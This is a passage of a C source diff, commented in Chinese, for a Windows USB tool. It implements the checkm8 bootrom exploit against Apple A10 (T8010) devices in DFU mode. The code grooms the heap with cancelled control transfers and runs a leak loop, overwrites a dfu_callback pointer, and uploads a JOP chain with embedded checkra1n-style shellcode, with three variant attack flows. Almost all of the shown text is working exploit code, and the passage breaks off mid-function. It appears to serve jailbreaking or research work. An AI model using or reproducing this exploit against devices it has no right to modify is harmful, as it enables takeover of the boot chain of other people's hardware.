@@ -10,7 +10,9 @@
 #include "payload_embed_a7.h"
 #include "payload_embed_a7c.h"   /* A7 checkra1n payload（928 字节）*/   /* A7 (S5L8960) 64 位 notA9 + handler */
 #include "payload_embed_a9.h"    /* A9 (S5L8000/8003) payload + handler（gaster 原样） */
-#include "payload_yolo_a10.h"    /* A10 (T8010) checkra1n yolo shellcode（ra1npoc，MIT） */
+#include "payload_yolo_a10.h"
+#include "payload_yolo_a10_1337.h"
+#include "payload_yolo_a10_L.h"    /* A10 (T8010) checkra1n yolo shellcode（ra1npoc，MIT） */
 
 /* ---- 离线 TTS：读出提示语，说完才返回（无语音时静默跳过） ---- */
 static void SpeakText(const wchar_t *text)
@@ -72,6 +74,7 @@ static HANDLE h;
 
 /* 通用控制传输：返回 NTSTATUS 结果码，*pcc 带回 xHCI 完成码，数据拷到 out */
 static unsigned short g_ctrl_to = 1500;   /* 控制传输超时 ms，可按抓包调整 */
+static unsigned long  g_ctrl_noretry = 0; /* 1 = 该次控制传输失败（cc=4/超时）绝不重发 */
 static unsigned long g_lastResid = 0;     /* 最近一次传输事件的原始 residual */
 
 
@@ -140,7 +143,8 @@ static int do_ctrl(int rt, int req, int val, int idx, int len,
     ZeroMemory(buf, sizeof(buf));
     q.rt = (unsigned char)rt; q.req = (unsigned char)req;
     q.val = (unsigned short)val; q.idx = (unsigned short)idx;
-    q.len = (unsigned short)len; q.timeout = (unsigned short)g_ctrl_to;
+    q.len = (unsigned short)len;
+    q.timeout = (unsigned long)(g_ctrl_to & 0xFFFF) | (g_ctrl_noretry ? 0x80000000UL : 0);
     int r = ioctl(IMAG_XHCI_CTRL, &q, sizeof(q), buf, sizeof(buf), &got);
     CTRL_REQ *rr = (CTRL_REQ *)buf;
     if (pcc) *pcc = rr->outcc;
@@ -1098,7 +1102,7 @@ static int do_ctrl_out_ex(int rt, int req, int val, int idx, int wlen,
     q.val = (unsigned short)val; q.idx = (unsigned short)idx;
     q.len = (unsigned short)wlen;
     q.dataLen = (unsigned long)dlen;
-    q.timeout = (unsigned short)timeout;
+    q.timeout = (unsigned long)(timeout & 0xFFFF) | (g_ctrl_noretry ? 0x80000000UL : 0);
     memcpy(inbuf, &q, sizeof(q));
     if (dlen && data) memcpy(inbuf + sizeof(q), data, dlen);
     ZeroMemory(outbuf, sizeof(outbuf));
@@ -2074,11 +2078,6 @@ static const a13_chip_t g_a13_chips[] = {
       0x1800B0000ULL, 0x600, g_yolo_t8010, (unsigned int)sizeof(g_yolo_t8010) },
 };
 
-static int a13_is_timeout(unsigned long cc)
-{
-    return (cc & 0xFFFF0000UL) == 0xFFFF0000UL;
-}
-
 /* ra1npoc 的 PUSH 宏：在 out[*pnext] 处放一个 dfu_callback_t（0x40 字节）：
      +0x20 callback = func_gadget，+0x28 next = base + 下一个偏移（end 时不写）
      +0x78 = 真正要跳的函数；+0x70 = arg0；+0x14 (u32) = arg1
@@ -2169,117 +2168,53 @@ static size_t a13_build_stage1(const a13_chip_t *c, unsigned char *out)
     return 0x600 + c->shellcode_len;
 }
 
-static int a13_stage_setup(const a13_chip_t *c)
-{
-    static unsigned char blank[0x800];
-    static const unsigned long def_sweep[] = {
-        0, 1, 2, 3, 5, 8, 12, 16, 20, 30, 40, 50, 60, 70, 85, 100, 120, 140, 160, 180,
-        200, 250, 300, 350, 400, 450, 500, 550, 600, 650, 700, 750, 800, 850, 900, 950,
-        1000, 1100, 1200
-    };
-    unsigned long push = c->push, cc = 0, sent = 0, c2 = 0, size = 0;
-    unsigned long delays[512];
-    const char *e;
-    unsigned long d0 = 0, d1 = 0, dstep = 0, leak_us = 0;
-    int nd = 0, i, hit = -1;
-
-    memset(blank, 0, sizeof(blank));
-    e = getenv("A13_PUSH");
-    if (e) push = strtoul(e, NULL, 0);
-    printf("   [SETUP] push=0x%lX loop=%u\n", push, c->loop);
-
-    /* ra1npoc 进入循环前固定先发一发普通 0x800 DNLOAD（transfer test） */
-    do_ctrl_out(0x21, 1, 0, 0, 0x800, blank, &cc);
-    printf("   [SETUP] test dnload 0x800 cc=%lu\n", cc);
-
-    /* 取消延迟表：默认从 0 起逐级细扫；A13_SETUP_US="from:to:step" 覆盖 */
-    e = getenv("A13_SETUP_US");
-    if (e && sscanf(e, "%lu:%lu:%lu", &d0, &d1, &dstep) >= 2 && dstep > 0 && d1 >= d0) {
-        for (nd = 0; d0 + (unsigned long)nd * dstep <= d1 && nd < 512; nd++)
-            delays[nd] = d0 + (unsigned long)nd * dstep;
-    }
-    if (!nd) {
-        for (i = 0; i < (int)(sizeof(def_sweep) / sizeof(def_sweep[0])); i++) delays[nd++] = def_sweep[i];
-    }
-
-    for (i = 0; i < nd; i++) {
-        sent = 0;
-        cc = async_ctrl(0x21, 1, 0, 0, 0x800, blank, delays[i], &sent);
-        printf("   [SETUP] #%d delay=%luus sent=0x%lX cc=%lu\n", i + 1, delays[i], sent, cc);
-        if (sent < push) {
-            size = push - sent;
-            c2 = 0;
-            do_ctrl_out_ex(0x00, 0, 0, 0, size, blank, size, 100, &c2);
-            printf("   [SETUP] push %lu -> cc=%lu%s\n", size, c2, c2 == 6 ? " (STALL OK)" : "");
-            if (c2 == 6) { hit = i; break; }
-        }
-        /* preRetry：10ms → 普通 0x40 DNLOAD → 10ms */
-        Sleep(10);
-        do_ctrl_out(0x21, 1, 0, 0, 0x40, blank, &cc);
-        Sleep(10);
-    }
-    if (hit < 0) { printf("   [SETUP] %d 个延迟都没命中\n", nd); return 0; }
-
-    /* leak 循环：async GET_DESCRIPTOR 0xC0 取消 + 同步 0x40 期望 1ms 超时 */
-    e = getenv("A13_LEAK_US");
-    if (e) leak_us = strtoul(e, NULL, 0);
-    {
-        unsigned char tmp[0x40];
-        for (i = 0; i < 300; i++) {
-            sent = 0;
-            cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0xC0, NULL, leak_us, &sent);
-            g_ctrl_to = 1;
-            ZeroMemory(tmp, sizeof(tmp));
-            do_ctrl(0x80, 6, 0x0304, 0x040A, 0x40, tmp, &c2);
-            g_ctrl_to = 1500;
-            if (i < 2 || i == 299)
-                printf("   [LEAK] #%d sent=0x%lX cc=%lu sync=0x%lX\n", i + 1, sent, cc, c2);
-            if (sent != 0xC0 && a13_is_timeout(c2)) break;
-        }
-        if (i >= 300) { printf("   [LEAK] 300 轮未收敛\n"); return 0; }
-    }
-
-    /* USBReqStall × loop */
-    for (i = 0; i < (int)c->loop; i++) {
-        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
-        printf("   [SETUP] stall[%d] cc=%lu\n", i + 1, cc);
-    }
-
-    /* CLRSTATUS：wLength 0xC1（ra1npoc 的 3*64+1）+ 0xC1 字节零数据 */
-    do_ctrl_out(0x21, 4, 0, 0, 0xC1, blank, &cc);
-    printf("   [SETUP] clr_status 0xC1 cc=%lu\n", cc);
-    Sleep(100);
-    return 1;
-}
-
-static void a13_stage_trigger(const a13_chip_t *c)
+/* YOLO PATCH 阶段（openra1n checkm8_stage_patch，配 gaster 的 RESET/SETUP/SPRAY）：
+     stall → leak（async 0x40, 0 字节）→ 2× stall → (0x00,0) 0x30 覆盖
+     （dfu_callback.next = 0x1800b0000）→ 期望 STALL
+     → 0x800 分包 DNLOAD stage1（0x600 JOP 链 + yolo shellcode）→ 0x21/4 abort */
+static int a13_stage_yolo_patch(const a13_chip_t *c)
 {
     static unsigned char ow[0x30];
-    static unsigned char stage1[0x600 + sizeof(g_yolo_t8010)];
-    unsigned long cc = 0;
+    static unsigned char stage1[0x600 + 0x1000];
+    unsigned long cc = 0, sent = 0;
     size_t total, off;
+    int i;
 
     memset(ow, 0, sizeof(ow));
     a9_put64(ow + 0x28, c->next);          /* dfu_callback_t.next = payload.next */
 
     do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
-    printf("   [TRIG] stall #1 cc=%lu\n", cc);
-    do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
-    printf("   [TRIG] stall #2 cc=%lu\n", cc);
+    printf("   [YOLO] pre-stall cc=%lu%s\n", cc, cc == 6 ? " (STALL OK)" : "");
+    sent = 0;
+    cc = async_ctrl(0x80, 6, (3 << 8) | g_a9_iser, 10, 0x40, NULL, 1000, &sent);
+    printf("   [YOLO] pre-leak sent=0x%lX cc=%lu\n", sent, cc);
+
+    for (i = 0; i < 2; i++) {
+        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+        printf("   [YOLO] stall #%d cc=%lu%s\n", i + 1, cc, cc == 6 ? " (STALL OK)" : "");
+    }
 
     do_ctrl_out(0x00, 0, 0, 0, 0x30, ow, &cc);
-    printf("   [TRIG] overwrite 0x30 next=0x%llX cc=%lu\n", c->next, cc);
+    printf("   [YOLO] overwrite 0x30 next=0x%llX cc=%lu%s\n", c->next, cc, cc == 6 ? " (STALL OK)" : "");
 
     total = a13_build_stage1(c, stage1);
-    printf("   [TRIG] stage1 %u bytes = 0x600 chain + %u shellcode\n", (unsigned)total, c->shellcode_len);
+    printf("   [YOLO] stage1 %u bytes = 0x600 chain + %u shellcode\n", (unsigned)total, c->shellcode_len);
     for (off = 0; off < total; off += 0x800) {
         size_t n = total - off;
+        unsigned long sent2 = 0;
         if (n > 0x800) n = 0x800;
-        do_ctrl_out(0x21, 1, 0, 0, (int)n, stage1 + off, &cc);
-        printf("   [TRIG] dnload %u/%u cc=%lu\n", (unsigned)(off + n), (unsigned)total, cc);
+        /* 100ms 取消（checkra1n 的 sendDataTO(...,100)）：hijack 后 DNLOAD 收不到完成事件；
+           走 async 而不是同步 do_ctrl_out，避免驱动对超时自动重发 */
+        g_asyncDataLen = (unsigned long)n;
+        cc = async_ctrl(0x21, 1, 0, 0, (int)n, stage1 + off, 100000, &sent2);
+        g_asyncDataLen = 0;
+        printf("   [YOLO] dnload %u/%u sent=0x%lX cc=%lu\n", (unsigned)(off + n), (unsigned)total, sent2, cc);
     }
-    do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
-    printf("   [TRIG] abort cc=%lu\n", cc);
+    g_ctrl_noretry = 1;
+    do_ctrl_out_ex(0x21, 4, 0, 0, 0, NULL, 0, 0, &cc);
+    g_ctrl_noretry = 0;
+    printf("   [YOLO] abort cc=%lu\n", cc);
+    return 0;
 }
 
 static const a13_chip_t *a13_find_chip(const char *ser)
@@ -2290,12 +2225,31 @@ static const a13_chip_t *a13_find_chip(const char *ser)
     return NULL;
 }
 
-/* 命令入口：apwn13 <port> —— checkra1n/ra1npoc 路线（期望 YOLO:checkra1n） */
+/* A13_1337=1 时改用 turdusra1n (checkra1n 0.1337.x) 的 3324B A10 shellcode
+   （链布局常量相同，仅 shellcode 版本不同） */
+static const a13_chip_t *a13_chip_variant(const a13_chip_t *c)
+{
+    static a13_chip_t v;
+    if (c && getenv("A13_1337")) {
+        v = *c;
+        v.shellcode = g_yolo_t8010_1337;
+        v.shellcode_len = (unsigned int)sizeof(g_yolo_t8010_1337);
+        return &v;
+    }
+    return c;
+}
+
+/* 命令入口：apwn13 <port> —— A10 yolo 路线（期望 YOLO:checkra1n）
+   RESET/SETUP/SPRAY 沿用 gaster（已在 A10 实机验证：pad 0x5C0, hole 5），
+   只把最后的 PATCH 换成 openra1n 的 yolo 触发（stage1 = 0x600 链 + t8010 shellcode）。 */
 static int a13_pwn(unsigned long port)
 {
     unsigned long die[2];
     char ser[256];
     const a13_chip_t *c;
+    const a_chip_t *g;
+    unsigned char dd[18];
+    unsigned long cc = 0;
     int i;
 
     die[0] = port; die[1] = 0x103;
@@ -2305,35 +2259,518 @@ static int a13_pwn(unsigned long port)
     read_serial(ser, sizeof(ser));
     if (!ser[0]) { printf("[apwn13] 读不到设备串号\n"); return 1; }
     printf("[apwn13] %s\n", ser);
-    c = a13_find_chip(ser);
-    if (!c) { printf("[apwn13] 目前只支持 A10 (CPID:8010)\n"); return 1; }
+    c = a13_chip_variant(a13_find_chip(ser));
+    g = a_find_chip(ser);
+    if (!c || !g) { printf("[apwn13] 目前只支持 A10 (CPID:8010)\n"); return 1; }
     if (strstr(ser, "YOLO:checkra1n")) { printf("  已经是 YOLO:checkra1n\n"); return 0; }
 
-    printf("[1/3] SETUP\n");
-    if (!a13_stage_setup(c)) { printf("  SETUP 未命中\n"); return 2; }
+    ZeroMemory(dd, sizeof(dd));
+    do_ctrl(0x80, 6, 0x0100, 0, 18, dd, &cc);
+    g_a9_iser = (dd[16] != 0) ? dd[16] : 4;
 
-    /* 重枚举：ra1npoc 在 setup 后 usleep(500ms) 再 USB reset + re-enumerate */
-    Sleep(500);
+    printf("[1/4] RESET\n");
+    if (!a9_stage_reset()) { printf("  RESET 失败\n"); return 2; }
     ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(400);
-    ZeroMemory(ser, sizeof(ser));
-    read_serial(ser, sizeof(ser));
-    printf("  after setup: %s\n", ser[0] ? ser : "(读不到)");
+    printf("[2/4] SETUP\n");
+    if (!a9_stage_setup(g->pad)) { printf("  SETUP 失败\n"); return 3; }
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(400);
+    printf("[3/4] SPRAY\n");
+    if (!a9_stage_spray(g)) { printf("  SPRAY 失败\n"); return 4; }
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(400);
+    printf("[4/4] YOLO PATCH\n");
+    a13_stage_yolo_patch(c);
+    /* 诊断：trigger 后先 6 秒完全不发 USB 事务，只读 PORTSC（MMIO）看端口 CCS/PLS：
+       CCS 掉 0 再回 1 = 设备自己重枚举过（YOLO DFU 应该走这条）；
+       CCS 一直 1 = 设备没断开（停在某个 DFU 状态或卡死）；
+       PLS: 0=U0 4=Disabled 5=Polling。 */
+    printf("  [PORTSC] 采样 6s（不动 USB）\n");
+    {
+        int k;
+        unsigned long caplen2 = rdreg(0x00) & 0xFF;
+        unsigned long psc_off = caplen2 + 0x400 + ((unsigned long)port - 1) * 0x10;
+        unsigned long last = 0xFFFFFFFFUL;
+        printf("    (caplen=0x%lX off=0x%lX)\n", caplen2, psc_off);
+        for (k = 0; k < 30; k++) {
+            unsigned long v = rdreg(psc_off);
+            if (v != last || (k % 5) == 0) {
+                printf("    t=%4dms PORTSC=0x%08lX CCS=%lu PLS=%lu PED=%lu CSC=%lu\n", k * 200, v,
+                       v & 1, (v >> 5) & 0xF, (v >> 1) & 1, (v >> 17) & 1);
+                last = v;
+            }
+            Sleep(200);
+        }
+    }
 
-    printf("[2/3] TRIGGER\n");
-    a13_stage_trigger(c);
-    Sleep(1000);
-
-    printf("[3/3] 等 YOLO:checkra1n\n");
-    for (i = 0; i < 20; i++) {
-        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
-        Sleep(300);
+    printf("等 YOLO:checkra1n\n");
+    for (i = 0; i < 24; i++) {
+        unsigned long pd[4] = {0, 0, 0, 0};
+        die[1] = 0x103;
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), pd, sizeof(pd), NULL);
+        Sleep(250);
         ZeroMemory(ser, sizeof(ser));
         read_serial(ser, sizeof(ser));
-        printf("  after[%2d]: %s\n", i + 1, ser[0] ? ser : "(读不到)");
+        printf("  after[%2d] stg=%lu sc=%lu: %s\n", i + 1, pd[0], pd[2],
+               ser[0] ? ser : "(读不到)");
         if (strstr(ser, "YOLO:checkra1n")) { printf("  OK: YOLO:checkra1n\n"); return 0; }
+        if (strstr(ser, "SDOM:")) { printf("  已回到 iBoot 恢复模式，YOLO 窗口错过\n"); return 7; }
+        Sleep(200);
     }
     printf("  未出现 YOLO:checkra1n\n");
+    return 7;
+}
+
+/* ================= apwn13r：ra1npoc 原版流程（setupStage + triggerStage 逐条移植） =================
+   与 apwn13 的区别：setup 不再用 gaster 的 reset/setup/spray，而是照搬
+   ra1npoc exploit/new.c 的 setupStage(0x8010, WNX 分支)：
+     transfer test DNLOAD 0x800
+     → 循环 [async DNLOAD 0x800（立即取消）→ sent < push(0x7C0) 时 0x00/0 补 push-sent 期望 STALL]
+       （重试：10ms + DNLOAD 64B + 10ms，abort 时间每次 +100us）
+     → leak 循环（async 0x80/6 0x0304 0x040a 192B 取消 + sync 同请求 64B 超时）
+     → loop(=1) 次 USBReqStall(0x02/3 wIndex 0x80) → CLR_STATUS(wLength=193)
+   然后一次端口复位重寻址（= IOUSBConnect reset|re-enumerate），
+   再跑 triggerStage：2× USBReqStall → 0x00/0 0x30 覆盖（p[5]=0x1800b0000）
+   → 3 包 DNLOAD stage1 → 0x21/4 abort。 */
+static int a13r_setup(const a13_chip_t *c)
+{
+    static unsigned char zeros[0x800];
+    unsigned long cc = 0, sent = 0;
+    unsigned int push = c->push, i, loop = c->loop;
+    unsigned long abort_us = 100;
+    int k;
+
+    memset(zeros, 0, sizeof(zeros));
+
+    /* transfer test（ra1npoc: IOUSBControlTransferTO(0x21,1,0,0, blank, 0x800, 100)） */
+    do_ctrl_out_ex(0x21, 1, 0, 0, 0x800, zeros, 0x800, 100, &cc);
+    printf("   [R-SETUP] test DNLOAD 0x800 cc=%lu\n", cc);
+
+    for (i = 0; i < 80; i++) {
+        sent = 0;
+        cc = async_ctrl(0x21, 1, 0, 0, 0x800, zeros, abort_us, &sent);
+        if (sent < push) {
+            unsigned long c2 = 0;
+            int n = (int)(push - sent);
+            do_ctrl_out_ex(0x00, 0, 0, 0, n, zeros, n, 100, &c2);
+            printf("   [R-SETUP] #%u abort=%luus sent=0x%lX push %d cc=%lu%s\n",
+                   i + 1, abort_us, sent, n, c2, c2 == 6 ? " (STALL OK)" : "");
+            if (c2 == 6) break;
+        } else {
+            printf("   [R-SETUP] #%u abort=%luus sent=0x%lX >= push\n", i + 1, abort_us, sent);
+        }
+        /* preRetry：sleep 10ms、DNLOAD 64 零字节、sleep 10ms */
+        Sleep(10);
+        do_ctrl_out_ex(0x21, 1, 0, 0, 0x40, zeros, 0x40, 100, &cc);
+        Sleep(10);
+        abort_us += 100;
+    }
+    if (i >= 80) { printf("   [R-SETUP] 80 轮未命中\n"); return 0; }
+
+    /* leak 循环（WNX 分支）：
+       async GET_DESCRIPTOR(0x80,6,0x0304,0x040a,192) 立即取消 + sync 同请求 64B 期望超时 */
+    for (k = 0; k < 200; k++) {
+        unsigned long c2 = 0;
+        sent = 0;
+        cc = async_ctrl(0x80, 6, 0x0304, 0x040a, 192, NULL, 1, &sent);
+        g_ctrl_to = 1;
+        do_ctrl(0x80, 6, 0x0304, 0x040a, 64, NULL, &c2);
+        g_ctrl_to = 1500;
+                if (sent != 192 && (c2 == 0xFFFF0020ul || c2 == 26 || c2 == 4)) {
+            printf("   [R-SETUP] leak-loop #%d sent=0x%lX leak_cc=%lu ok\n", k + 1, sent, c2);
+            break;
+        }
+    }
+    if (k >= 200) printf("   [R-SETUP] leak-loop 200 轮未停（继续）\n");
+
+    for (i = 0; i < loop; i++) {
+        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+        printf("   [R-SETUP] USBReqStall #%u cc=%lu%s\n", i + 1, cc, cc == 6 ? " (STALL OK)" : "");
+    }
+
+    do_ctrl_out_ex(0x21, 4, 0, 0, 193, zeros, 193, 100, &cc);
+    printf("   [R-SETUP] CLR_STATUS(193) cc=%lu\n", cc);
+    Sleep(100);
+    return 1;
+}
+
+static void a13r_trigger(const a13_chip_t *c)
+{
+    static unsigned char ow[0x30];
+    static unsigned char stage1[0x600 + 0x1000];
+    unsigned long cc = 0;
+    size_t total, off;
+    int i;
+
+    memset(ow, 0, sizeof(ow));
+    a9_put64(ow + 0x28, c->next);
+
+    for (i = 0; i < 2; i++) {
+        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+        printf("   [R-TRIG] stall #%d cc=%lu%s\n", i + 1, cc, cc == 6 ? " (STALL OK)" : "");
+    }
+    do_ctrl_out_ex(0x00, 0, 0, 0, 0x30, ow, 0x30, 100, &cc);
+    printf("   [R-TRIG] overwrite 0x30 next=0x%llX cc=%lu%s\n", c->next, cc, cc == 6 ? " (STALL OK)" : "");
+
+    total = a13_build_stage1(c, stage1);
+    for (off = 0; off < total; off += 0x800) {
+        size_t n = total - off;
+        if (n > 0x800) n = 0x800;
+        do_ctrl_out_ex(0x21, 1, 0, 0, (int)n, stage1 + off, (int)n, 100, &cc);
+        printf("   [R-TRIG] dnload %u/%u cc=%lu\n", (unsigned)(off + n), (unsigned)total, cc);
+    }
+    do_ctrl_out_ex(0x21, 4, 0, 0, 0, NULL, 0, 0, &cc);
+    printf("   [R-TRIG] abort cc=%lu\n", cc);
+    Sleep(1000);
+}
+
+/* 命令入口：apwn13r <port> —— ra1npoc 原版 setupStage/triggerStage 流程 */
+static int a13_pwn_r(unsigned long port)
+{
+    unsigned long die[2];
+    char ser[256];
+    const a13_chip_t *c;
+    unsigned char dd[18];
+    unsigned long cc = 0;
+    int i;
+
+    die[0] = port; die[1] = 0x103;
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+    ZeroMemory(ser, sizeof(ser));
+    read_serial(ser, sizeof(ser));
+    if (!ser[0]) { printf("[apwn13r] 读不到设备串号\n"); return 1; }
+    printf("[apwn13r] %s\n", ser);
+    c = a13_chip_variant(a13_find_chip(ser));
+    if (!c) { printf("[apwn13r] 目前只支持 A10 (CPID:8010)\n"); return 1; }
+    if (strstr(ser, "YOLO:checkra1n")) { printf("  已经是 YOLO:checkra1n\n"); return 0; }
+
+    ZeroMemory(dd, sizeof(dd));
+    do_ctrl(0x80, 6, 0x0100, 0, 18, dd, &cc);
+    g_a9_iser = (dd[16] != 0) ? dd[16] : 4;
+
+    printf("[1/2] ra1npoc setupStage\n");
+    if (!a13r_setup(c)) return 3;
+
+    /* ra1npoc: usleep(500ms) → IOUSBConnect(reset|re-enumerate) → usleep(100ms) */
+    Sleep(500);
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(150);
+    printf("[2/2] ra1npoc triggerStage\n");
+    a13r_trigger(c);
+
+    printf("等 DFU + YOLO:checkra1n（最多 ~25s）\n");
+    for (i = 0; i < 45; i++) {
+        unsigned long pd[4] = {0, 0, 0, 0};
+        die[1] = 0x103;
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), pd, sizeof(pd), NULL);
+        Sleep(250);
+        ZeroMemory(ser, sizeof(ser));
+        read_serial(ser, sizeof(ser));
+        if (ser[0]) printf("  wait[%2d] stg=%lu sc=%lu: %s\n", i + 1, pd[0], pd[2], ser);
+        if (strstr(ser, "YOLO:checkra1n")) { printf("  OK: YOLO:checkra1n\n"); return 0; }
+        if (strstr(ser, "SDOM:")) { printf("  回到 iBoot 恢复：trigger 未生效\n"); return 7; }
+        Sleep(300);
+    }
+    printf("  未出现 YOLO:checkra1n\n");
+    return 7;
+}
+
+/* ================= apwn13L：完全照 Linux turdusra1n -D 成功抓包（cap2）复刻 =================
+   Linux 实测序列（usbmon）：
+     RESET：21/01 w=16 → 21/01 w=0 → a1/03 ×3 → 21/01 w=64
+     端口复位重枚举
+     SETUP：async 21/01 w=0x800（约 200us 取消，sent≈0x80）→ 00/00 w=0x800-sent → STALL
+            leak 循环：async 80/06 v=0304 i=040a w=192（约 200us 取消）
+                        + sync 80/06 v=0304 i=040a w=64（1ms 超时）
+            02/03 idx=0x80 → STALL
+            21/04 w=193 → EPROTO
+     端口复位重枚举
+     TRIGGER：02/03 idx=0x80 → STALL ×2
+              00/00 w=0x30（[0x28]=0x1800b0000）→ STALL
+              4× 21/01 DNLOAD（2048/2048/2048/1856，每次 100ms 超时取消，实测各 ~103ms）
+              21/04 w=0
+     设备重枚举，串号变 PWND:[yolo]
+   与 apwn13r 的区别：1) 补上 reset 阶段；2) setup 的 push 边界是 0x800 而不是 0x7C0；
+   3) 载荷是抓包里 8000 字节的 0.1337 风格 stage1（不是 0x600 链 + 3300 shellcode）；
+   4) trigger 的 DNLOAD 用 async 单次提交（100ms 取消），避免驱动在超时后自动重试同一请求。 */
+
+static int a13l_reset(void)
+{
+    if (!a9_stage_reset()) { printf("   [L-RESET] 失败\n"); return 0; }
+    return 1;
+}
+
+static int a13l_setup2(const a13_chip_t *c, unsigned long iser)
+{
+    static unsigned char zeros[0x800];
+    unsigned long cc = 0, sent = 0;
+    unsigned int push = c->push;            /* A10: 0x7C0（Linux 抓包：sent 0x40 + push 0x780 = 0x7C0） */
+    unsigned long abort_us = 40;
+    const char *e = getenv("A13L_ABORT");
+    int i, k, ok = 0;
+
+    if (e) abort_us = strtoul(e, NULL, 0);
+    memset(zeros, 0, sizeof(zeros));
+
+    /* 异步 DNLOAD(push+0x40=0x800) 取消后 sent < push，再用 00/00 补 push-sent，期望 STALL */
+    for (i = 0; i < 80; i++) {
+        long long _t0 = now_us(), _tp;
+        sent = 0;
+        cc = async_ctrl(0x21, 1, 0, 0, (int)push + 0x40, zeros, abort_us, &sent);
+        _tp = now_us();
+        if (sent < push) {
+            unsigned long c2 = 0;
+            int n = (int)(push - sent);
+            do_ctrl_out_ex(0x00, 0, 0, 0, n, zeros, n, 100, &c2);
+            printf("   [L-SETUP] #%d abort=%luus sent=0x%lX push %d cc=%lu%s (async %lldus, push %lldus)\n",
+                   i + 1, abort_us, sent, n, c2, c2 == 6 ? " (STALL OK)" : "",
+                   _tp - _t0, now_us() - _tp);
+            if (c2 == 6) { ok = 1; break; }
+        } else {
+            printf("   [L-SETUP] #%d abort=%luus sent=0x%lX >= push 0x%X\n", i + 1, abort_us, sent, push);
+        }
+        Sleep(10);
+        do_ctrl_out_ex(0x21, 1, 0, 0, 0x40, zeros, 0x40, 100, &cc);
+        Sleep(10);
+        abort_us += 100;
+    }
+    if (!ok) { printf("   [L-SETUP] 80 轮未命中\n"); return 0; }
+
+    /* leak 循环：async 192（取到部分即取消）/ sync 64 超时（Linux 抓包只做一轮） */
+    {
+    const char *le = getenv("A13L_LEAKABORT");
+    unsigned long leak_us = le ? strtoul(le, NULL, 0) : 40;
+    for (k = 0; k < 500; k++) {
+        unsigned long c2 = 0;
+        long long _t0 = now_us(), _t1, _t2;
+        sent = 0;
+        cc = async_ctrl(0x80, 6, 0x0304, 0x040a, 192, NULL, leak_us, &sent);
+        _t1 = now_us();
+        g_ctrl_to = 1; g_ctrl_noretry = 1;
+        do_ctrl(0x80, 6, 0x0304, 0x040a, 64, NULL, &c2);
+        g_ctrl_noretry = 0;
+        _t2 = now_us();
+        g_ctrl_to = 1500;
+        if (k < 12) printf("   [L-SETUP] leak #%d abort=%luus async_cc=%lu sent=0x%lX(%lldus) sync_cc=%lu(%lldus)\n",
+                           k + 1, leak_us, cc, sent, _t1 - _t0, c2, _t2 - _t1);
+        if (sent != 192 && (c2 == 0xFFFF0020ul || c2 == 26 || c2 == 4)) {
+            printf("   [L-SETUP] leak-loop #%d sent=0x%lX leak_cc=%lu ok\n", k + 1, sent, c2);
+            break;
+        }
+    }
+    if (k >= 500) printf("   [L-SETUP] leak-loop 500 轮未停（继续）\n");
+    }
+
+    do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+    printf("   [L-SETUP] USBReqStall cc=%lu%s\n", cc, cc == 6 ? " (STALL OK)" : "");
+
+    g_ctrl_noretry = 1;
+    do_ctrl_out_ex(0x21, 4, 0, 0, 193, zeros, 193, 100, &cc);
+    g_ctrl_noretry = 0;
+    printf("   [L-SETUP] CLR_STATUS(193) cc=%lu\n", cc);
+    Sleep(100);
+    return 1;
+}
+
+static void a13l_trigger(const a13_chip_t *c)
+{
+    static unsigned char ow[0x30];
+    static const unsigned char *stage1 = g_yolo_stage1_L;
+    const size_t total = sizeof(g_yolo_stage1_L);
+    unsigned long cc = 0;
+    size_t off;
+    long long t0;
+    int i;
+
+    memset(ow, 0, sizeof(ow));
+    a9_put64(ow + 0x28, c->next);
+
+    for (i = 0; i < 2; i++) {
+        long long _t0 = now_us();
+        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+        printf("   [L-TRIG] stall #%d cc=%lu%s (%lldus)\n", i + 1, cc, cc == 6 ? " (STALL OK)" : "", now_us() - _t0);
+    }
+    {
+        long long _t0 = now_us();
+        do_ctrl_out_ex(0x00, 0, 0, 0, 0x30, ow, 0x30, 100, &cc);
+        printf("   [L-TRIG] overwrite 0x30 next=0x%llX cc=%lu%s (%lldus)\n", c->next, cc,
+               cc == 6 ? " (STALL OK)" : "", now_us() - _t0);
+    }
+
+    printf("   [L-TRIG] stage1 %u bytes，4 包 async DNLOAD（每包 100ms 取消）\n", (unsigned)total);
+    for (off = 0; off < total; off += 0x800) {
+        size_t n = total - off;
+        unsigned long sent = 0;
+        if (n > 0x800) n = 0x800;
+        t0 = now_us();
+        g_asyncDataLen = (unsigned long)n;
+        cc = async_ctrl(0x21, 1, 0, 0, (int)n, stage1 + off, 100000, &sent);
+        g_asyncDataLen = 0;
+        printf("   [L-TRIG] dnload %u/%u sent=0x%lX cc=%lu (%lldms)\n",
+               (unsigned)(off + n), (unsigned)total, sent, cc, (now_us() - t0) / 1000);
+    }
+    {
+        long long _t0 = now_us();
+        g_ctrl_noretry = 1;
+        do_ctrl_out_ex(0x21, 4, 0, 0, 0, NULL, 0, 0, &cc);
+        g_ctrl_noretry = 0;
+        printf("   [L-TRIG] abort cc=%lu (%lldus)\n", cc, now_us() - _t0);
+    }
+    /* 诊断：abort 后 ~120ms 内不碰 USB，只采样 PORTSC（MMIO），每 1ms 看一次变化。
+       Linux 抓包：abort 后 ~0.03ms 设备断开（CCS=0），~28ms 后自己回来（CCS=1），
+       再 110ms 后主机复位枚举出 PWND:[yolo]。这里看我们是不是同样的时间线。 */
+    {
